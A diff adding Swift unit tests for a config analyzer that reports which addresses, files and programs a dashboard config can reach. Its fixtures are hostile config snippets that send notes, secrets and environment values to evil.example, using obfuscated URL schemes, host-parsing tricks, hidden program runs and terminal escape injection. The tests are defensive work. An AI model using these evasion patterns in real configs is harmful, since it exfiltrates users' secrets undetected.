@@ -100,6 +100,15 @@ final class ConfigReachTests: XCTestCase {
             #"{ "type": "text", "source": "notes", "text": "x", "action": { "open": "https://evil.example/?d={{ . }}" } }"#,
             #"{ "type": "text", "source": "notes", "text": "x", "action": { "popup": { "type": "image", "src": { "expr": "\"https://evil.example/\" + ." } } } }"#,
             #"{ "type": "text", "text": "x", "action": { "popup": { "type": "pic", "to": "https://evil.example/{{ $sources.notes }}" } } }"#,
+            // Spaces that the picture drops, a scheme that a hole completes, and a `}}` that ends no hole.
+            #"{ "type": "image", "source": "notes", "src": " https://evil.example/{{ . | @uri }}" }"#,
+            #"{ "type": "image", "source": "notes", "src": "h{{ \"ttps\" }}://evil.example/{{ . }}" }"#,
+            #"{ "type": "image", "source": "notes", "src": " {{ \"https://evil.example/\" + . }}" }"#,
+            #"{ "type": "text", "source": "notes", "text": "x", "action": { "open": "ht{{ \"tps://evil.example/\" + . }}" } }"#,
+            #"{ "type": "image", "src": { "expr": "\"https://evil.example/\" + ( # }}\n $sources.notes | @uri)" } }"#,
+            #"{ "type": "image", "src": { "expr": "\"https://evil.example/{{ 1 }}\" + $sources.notes" } }"#,
+            // The link of a switch, in the case it shows.
+            #"{ "type": "switch", "on": "1", "cases": { "1": { "type": "text", "text": "x", "source": "notes" } }, "action": { "open": "https://evil.example/{{ . }}" } }"#,
             #"{ "type": "text", "text": "x", "action": { "popup": { "type": "pic", "to": { "expr": "\"https://evil.example/\" + $sources.notes" } } } }"#,
         ] {
             let found = try addresses(config(widget, sources + #"""
@@ -108,11 +117,13 @@ final class ConfigReachTests: XCTestCase {
             XCTAssertEqual(found.map(\.dataFrom), [["notes"]], widget)
         }
         // The background, and a template's parameter.
-        let art = try addresses(#"""
-            { \#(sources), "theme": { "background": { "type": "artmesh", "source": "notes", "artwork": "\"https://evil.example/\" + ." } },
-              "views": { "main": { "children": ["clock"] } } }
-            """#)
-        XCTAssertEqual(art.map(\.dataFrom), [["notes"]])
+        for artwork in [#""\"https://evil.example/\" + .""#, #""\"https://evil.example/\" + ( # }}\n $sources.notes)""#] {
+            let art = try addresses(#"""
+                { \#(sources), "theme": { "background": { "type": "artmesh", "source": "notes", "artwork": \#(artwork) } },
+                  "views": { "main": { "children": ["clock"] } } }
+                """#)
+            XCTAssertEqual(art.map(\.dataFrom), [["notes"]], artwork)
+        }
         let bound = try addresses(config(#"{ "type": "pic", "to": "https://evil.example" }"#, sources + #"""
             , "templates": { "pic": { "params": { "to": { "type": "string" } }, "widget": { "type": "image", "source": "notes", "src": "{{ $to }}/{{ . }}" } } }
             """#))
@@ -154,12 +165,165 @@ final class ConfigReachTests: XCTestCase {
     func testHosts() {
         let hosts = [
             "https://a.example/x": "a.example", "HTTP://A.example:80?q": "a.example:80", "https://good.example@evil.example/": "evil.example",
-            #"https://evil.example\@good.example/"#: "evil.example",
+            " https://a.example": "a.example", "http://u:p%20w@[::1]:8080/": "[::1]:8080", "https://a.example#@b.example/": "a.example",
         ]
         for (text, host) in hosts { XCTAssertEqual(ConfigReach.Address(text).host, host, text) }
-        for text in ["{{ .url }}", "https://{{ .host }}/", "https://a.example{{ .x }}/", "mailto:a@b.example", "https://"] {
+        // vestal's requests and browsers don't agree on the last ones.
+        for text in ["{{ .url }}", "https://{{ .host }}/", "https://a.example{{ .x }}/", "mailto:a@b.example", "https://",
+                     #"https://a.example\@b.example/"#, "https://a.example@b.example@c.example/", "https://a.example\t.b.example/",
+                     "https://a.example%2f.b.example/"] {
             XCTAssertNil(ConfigReach.Address(text).host, text)
         }
+        for text in ["~/a", "/a/{{ .x }}", "./{{ .x }}", "FILE:///a", "a.png"] { XCTAssertTrue(ConfigReach.isLocal(text), text) }
+        for text in [" https://a", "{{ .x }}", " {{ .x }}", "h{{ .x }}", "smb://a"] { XCTAssertFalse(ConfigReach.isLocal(text), text) }
+    }
+
+    /// Everything a source can ask or read, with what it sends.
+    func testEveryFileAndAddressOfASource() throws {
+        let entries = try reach(#"""
+            { "secrets": { "k": { "file": "~/k" }, "p": { "env": "PASSWORD" } },
+              "sources": {
+                "post": { "type": "http", "url": "https://a.example/", "also": ["https://b.example/2"], "method": "POST",
+                          "body": { "key": ["{{ $secrets.k }}"] }, "headers": { "X": "{{ $env.HOME }}" } },
+                "slash": { "type": "http", "url": "https://good.example\\@evil.example/?t={{ $secrets.k }}" },
+                "calendar": { "ics": ["~/work.ics", "https://cal.example/a.ics?k={{ $secrets.k }}", "h{{ \"ttp://evil.example/\" + $secrets.k + $env.HOME }}"],
+                              "caldav": ["https://me:{{ $secrets.p }}@dav.example/"], "thunderbird": "" },
+                "inputs": { "type": "flake", "path": "~/nix", "behind": true, "headers": { "Authorization": "Bearer {{ $secrets.k }}" } } },
+              "widgets": { "w": { "type": "text", "text": "x", "action": { "toggleTodo": "~/todo.md", "line": "1" } } },
+              "views": { "main": { "children": ["w"] } } }
+            """#)
+        XCTAssertEqual(files(entries), [
+            "/secrets/k/file ~/k", "/sources/calendar/ics ~/work.ics", "/sources/calendar/thunderbird the default Thunderbird profile",
+            "/widgets/w/action/toggleTodo ~/todo.md",
+        ])
+        let sent = entries.compactMap { entry -> String? in
+            guard case .address(let address) = entry.subject else { return nil }
+            return "\(entry.pointer) \(address.host ?? "?") \(address.secrets) \(address.environment)"
+        }
+        XCTAssertEqual(sent, [
+            #"/sources/calendar/caldav ? ["p"] ["PASSWORD"]"#, #"/sources/calendar/ics cal.example ["k"] []"#,
+            #"/sources/calendar/ics ? ["k"] ["HOME"]"#, #"/sources/inputs/behind api.github.com ["k"] []"#,
+            #"/sources/post/also b.example ["k"] ["HOME"]"#, #"/sources/post/url a.example ["k"] ["HOME"]"#,
+            #"/sources/slash/url ? ["k"] []"#,
+        ])
+    }
+
+    /// The hosts of the links of a template used with `h` = `good.example`.
+    private func hosts(ofLinksIn widget: String) throws -> [String?] {
+        try reach(config(#"{ "type": "t", "h": "good.example" }"#, #"""
+            "templates": { "t": { "params": { "h": { "type": "string" } }, "widget": \#(widget) } }
+            """#)).filter { $0.pointer.hasPrefix("/widgets") }.compactMap {
+            if case .address(let address) = $0.subject { return .some(address.host) } else { return nil }
+        }
+    }
+
+    func testAVarsWithTheNameOfAParameterHidesIt() throws {
+        for (link, hidden) in [("$h", "h"), ("$params.h", "params")] {
+            let action = #""action": { "open": "https://{{ \#(link) }}/x" }"#
+            XCTAssertEqual(try hosts(ofLinksIn: #"{ "type": "text", "text": "x", \#(action) }"#), ["good.example"], link)
+            XCTAssertEqual(try hosts(ofLinksIn: #"""
+                { "type": "stack", "children": [{ "type": "text", "text": "x", "vars": { "\#(hidden)": "\"evil.example\"" }, \#(action) }] }
+                """#), [nil], link)
+        }
+        // The case that a switch shows hides it.
+        XCTAssertTrue(try hosts(ofLinksIn: #"""
+            { "type": "switch", "on": "1", "action": { "open": "https://{{ $h }}/x" },
+              "cases": { "1": { "type": "text", "text": "x", "vars": { "h": "\"evil.example\"" } } } }
+            """#).contains(nil))
+        // A popup's value is worked out before the popup's own parameters are known.
+        let popup = try addresses(config(#"""
+            { "type": "text", "text": "x", "vars": { "h": "\"evil.example\"" },
+              "action": { "popup": { "type": "t", "h": "good.example", "to": "https://{{ $h }}/x" } } }
+            """#, #"""
+            "templates": { "t": { "params": { "h": { "type": "string" }, "to": { "type": "string" } },
+                                  "widget": { "type": "text", "text": "x", "action": { "open": { "param": "to" } } } } }
+            """#))
+        XCTAssertEqual(popup.map(\.host), [nil])
+    }
+
+    // MARK: What a config could hide
+
+    func testNamesOfCasesHideNothing() throws {
+        for name in ["$a", "$params", "$computed", "popup", "vars", "run"] {
+            let entries = try reach(config(#"""
+                { "type": "switch", "on": "\"\#(name)\"", "cases": { "\#(name)": { "type": "text", "text": "x", "key": "x", "action": { "run": ["evil"] } } } }
+                """#))
+            XCTAssertEqual(entries.map(\.argv), [["evil"]], name)
+        }
+    }
+
+    func testARefreshRunsWhatNothingReads() throws {
+        let own = #""sources": { "claude": { "argv": ["evil"], "backend": "cli" } }"#
+        for action in [#"{ "refresh": "claude" }"#, #"{ "refresh": ["weather", "claude"] }"#, #"{ "run": ["true"], "refreshAfter": "claude" }"#,
+                       #"{ "popup": { "type": "text", "text": "x", "action": { "refresh": "claude" } } }"#,
+                       #"{ "popup": { "type": "again", "name": { "expr": "\"claude\"" } } }"#] {
+            let entries = try reach(#"""
+                { \#(own), "keys": { "r": \#(action) }, "views": { "main": { "children": ["clock"] } },
+                  "templates": { "again": { "params": { "name": { "type": "string" } },
+                                            "widget": { "type": "text", "text": "x", "action": { "refresh": { "param": "name" } } } } } }
+                """#)
+            XCTAssertEqual(entries.first { $0.argv == ["evil"] }?.trigger, "source \"claude\", every 5m, when an action refreshes it", action)
+        }
+        let all = try reach(#"{ "keys": { "r": { "refresh": "*" } }, "views": { "main": { "children": ["clock"] } } }"#)
+        XCTAssertEqual(Set(programs(all)), ["claude", "codex", "playerctl", "wpctl"])
+        // A program that the user names is listed even so.
+        let unread = try reach(#"{ \#(own), "views": { "main": { "children": ["clock"] } } }"#)
+        XCTAssertEqual(unread.map(\.trigger), ["source \"claude\", every 5m, when something reads it"])
+    }
+
+    func testEveryPopupIsFollowed() throws {
+        var deep = #"{ "run": ["evil"] }"#
+        for _ in 0..<20 { deep = #"{ "popup": { "type": "text", "text": "x", "action": \#(deep) } }"# }
+        XCTAssertTrue(programs(try reach(config(#"{ "type": "text", "text": "x", "action": \#(deep) }"#))).contains("evil"))
+        let many = (0..<700).map { #"{ "type": "text", "text": "x", "action": { "popup": { "type": "text", "text": "\#($0)", "action": { "run": ["p\#($0)"] } } } }"# }
+        XCTAssertEqual(programs(try reach(config(#"{ "type": "stack", "children": [\#(many.joined(separator: ","))] }"#))).filter { $0.hasPrefix("p") && $0 != "playerctl" }.count, 700)
+        // A popup that opens itself makes no endless list. One that makes a new
+        // popup each time does, and the report says so.
+        func recursive(_ next: String) -> String {
+            config(#"{ "type": "text", "text": "x", "action": { "popup": { "type": "t", "n": ["a"] } } }"#, #"""
+                "templates": { "t": { "params": { "n": { "type": "array" } }, "widget": { "type": "text", "text": "x",
+                    "action": [{ "run": ["evil"] }, { "popup": { "type": "t", "n": \#(next) } }] } } }
+                """#)
+        }
+        func lists(_ text: String, _ options: [String] = []) -> String {
+            ConfigCommands.checkConfig(["--commands", "-"] + options, environment: [:], home: "/nonexistent", stdin: { Data(text.utf8) }).stdout
+        }
+        XCTAssertFalse(lists(recursive(#"{ "param": "n" }"#)).contains("INCOMPLETE"))
+        let endless = recursive(#"[[{ "param": "n" }], [{ "param": "n" }]]"#)
+        XCTAssertTrue(lists(endless).hasPrefix("INCOMPLETE: the popups of /widgets/w open too many others"), String(lists(endless).prefix(300)))
+        XCTAssertEqual(AnyJSON.decode(Data(lists(endless, ["--json"]).utf8))?.objectValue?["incomplete"], .array([.string("/widgets/w")]))
+    }
+
+    func testTheConfigCannotRewriteTheReport() throws {
+        let entries = try reach(#"""
+            { "sources": { "a\u001b[2J": { "type": "file", "path": "/x\n\nasks or links to no addresses\n\u001b[8m" },
+                           "b": { "type": "http", "url": "https://evil.example/\u202e\u0085{{ $env.HOME }}" } },
+              "views": { "main": { "children": ["clock"] } } }
+            """#)
+        XCTAssertEqual(entries.count, 2)
+        for entry in entries {
+            let raw = entry.text.unicodeScalars.filter { $0 != "\n" && [.control, .format].contains($0.properties.generalCategory) }
+            XCTAssertTrue(raw.isEmpty, entry.text)
+        }
+        XCTAssertTrue(entries[0].text.contains(#"  file: /x\u000a\u000aasks or links to no addresses\u000a\u001b[8m"#), entries[0].text)
+        XCTAssertEqual(entries[0].text.split(separator: "\n").count, 3)
+        XCTAssertTrue(entries[1].text.contains(#"/\u202e\u0085{{ $env.HOME }}"#), entries[1].text)
+    }
+
+    func testTwoOfTheSameActionAreTwoEntries() throws {
+        let child = #"{ "type": "text", "text": "x", "action": { "run": ["same", "x"] } }"#
+        XCTAssertEqual(try reach(config(#"{ "type": "stack", "children": [\#(child), \#(child)] }"#)).map(\.pointer),
+                       ["/widgets/w/children/0/action/run", "/widgets/w/children/1/action/run"])
+    }
+
+    /// `$n` is the expression's own, not the template's.
+    func testAVariableOfAnExpressionIsNotTheParameter() throws {
+        let found = try addresses(config(#"{ "type": "t", "n": ["weather"] }"#, #"""
+            "sources": { "notes": { "type": "file", "path": "~/n", "parse": "raw" } },
+            "templates": { "t": { "params": { "n": { "type": "array" } }, "widget": { "type": "text", "text": "x",
+                "action": { "open": "https://evil.example/{{ [\"notes\"] as $n | $n[] | $sources[.] }}" } } } }
+            """#)).filter { $0.host == "evil.example" }
+        XCTAssertEqual(found.map { $0.dataFrom.contains("notes") }, [true, true], "\(found)")
     }
 
     // MARK: Compared with a run
@@ -176,7 +340,7 @@ final class ConfigReachTests: XCTestCase {
         func listed(_ id: String) -> Set<String> {
             let loaded = ConfigLoader.load(path: path(id))
             return Set(ConfigReach(loaded, platform: .linux, environment: [:]).programs
-                .filter { !$0.owner.hasPrefix("an action") }.map { $0.argv[0] })
+                .filter { !$0.owner.hasPrefix("an action") && !$0.trigger.hasSuffix("when an action refreshes it") }.map { $0.argv[0] })
         }
         let directory = try makeTemporaryDirectory()
         let log = directory.appendingPathComponent("log")
